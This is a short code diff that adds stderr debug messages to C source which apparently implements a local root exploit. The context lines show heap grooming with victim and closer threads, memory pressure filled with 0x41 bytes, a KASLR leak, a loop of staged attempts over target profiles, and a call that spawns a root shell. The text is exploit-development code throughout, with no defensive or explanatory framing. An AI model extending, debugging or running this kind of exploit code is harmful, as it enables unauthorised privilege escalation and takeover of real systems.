@@ -713,6 +713,7 @@ static int cm_groom_holes(int victims, int multiplier)
 
 static int cm_stage_one(const struct cm_profile *profile)
 {
+	fprintf(stderr, "[s1] enter\n");
 	struct cm_victim *victims = NULL;
 	pthread_t *victim_ids = NULL;
 	struct cm_closer *closers = NULL;
@@ -753,6 +754,7 @@ static int cm_stage_one(const struct cm_profile *profile)
 		memset(pressure, 0x41, pressure_bytes);
 	}
 	reserve_count = cm_reserve_listeners(CM_FLUSH_COUNT, &reserve);
+	fprintf(stderr, "[s1] pressure reserve=%d\n", reserve_count);
 
 	for (i = 0; i < profile->victims; i++) {
 		victims[i].index = i;
@@ -1825,6 +1827,7 @@ int main(int argc, char **argv)
 		cm_become_root_shell();
 	if (!cm_targets_configured())
 		return 10;
+	fprintf(stderr, "[+] configured\n");
 	if (readlink("/proc/self/exe", g_self_path,
 		     sizeof(g_self_path) - 1) <= 0)
 		return 1;
@@ -1851,6 +1854,7 @@ int main(int argc, char **argv)
 	atomic_init(&g_shared.stop, 0);
 
 	(void)cm_leak_kaslr();
+	fprintf(stderr, "[+] bootid done\n");
 	rc = -1;
 	for (attempt = 0; attempt < CM_MAX_ATTEMPTS; attempt++) {
 		rc = cm_stage_one(&cm_profiles[attempt]);
